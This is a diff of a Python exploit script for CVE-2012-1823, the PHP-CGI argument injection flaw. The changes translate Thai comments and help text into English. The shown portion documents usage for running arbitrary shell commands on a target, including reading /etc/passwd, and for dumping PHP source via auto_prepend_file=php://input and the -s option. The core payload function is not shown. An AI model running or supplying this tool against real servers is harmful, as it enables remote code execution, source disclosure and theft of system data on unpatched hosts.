@@ -1,16 +1,16 @@
 #!/usr/bin/env python3
 """PHP-CGI argument injection (CVE-2012-1823).
 
-PHP ที่รันเป็น CGI จะตีความ query string เป็น command-line option
-ทำให้ผู้โจมตีสั่ง `-s` (แสดง source) หรือ `-d` (แก้ ini) ได้
+PHP running as CGI interprets the query string as command-line options,
+allowing an attacker to pass `-s` (show source) or `-d` (change ini).
 
-ตัวอย่าง
--------
+Examples
+--------
 python tools/php_cgi_cve_2012_1823.py --url http://target/index.php --source
 python tools/php_cgi_cve_2012_1823.py --url http://target/index.php --cmd id
 python tools/php_cgi_cve_2012_1823.py --url http://target/index.php --cmd "cat /etc/passwd"
 
-หมายเหตุ: ต้องเป็น PHP แบบ CGI/SAPI ที่ยังไม่แพตช์ (PHP < 5.3.12 / 5.4.2)
+Note: the target must run an unpatched CGI/SAPI PHP (PHP < 5.3.12 / 5.4.2).
 """
 
 import argparse
@@ -22,7 +22,7 @@ import sys
 try:
     import requests
 except ImportError:
-    sys.exit("ต้องติดตั้ง requests ก่อน: pip install requests")
+    sys.exit("requests is required: pip install requests")
 
 try:
     sys.stdout.reconfigure(encoding="utf-8")
@@ -46,8 +46,8 @@ def rce(session, url, cmd):
 def main():
     ap = argparse.ArgumentParser(description="CVE-2012-1823 PHP-CGI argument injection")
     ap.add_argument("--url", required=True, help="http://target/index.php")
-    ap.add_argument("--source", action="store_true", help="ดึง source ด้วย -s")
-    ap.add_argument("--cmd", help="รันคำสั่ง shell ผ่าน auto_prepend_file=php://input")
+    ap.add_argument("--source", action="store_true", help="dump source with -s")
+    ap.add_argument("--cmd", help="run a shell command via auto_prepend_file=php://input")
     args = ap.parse_args()
 
     s = requests.Session()
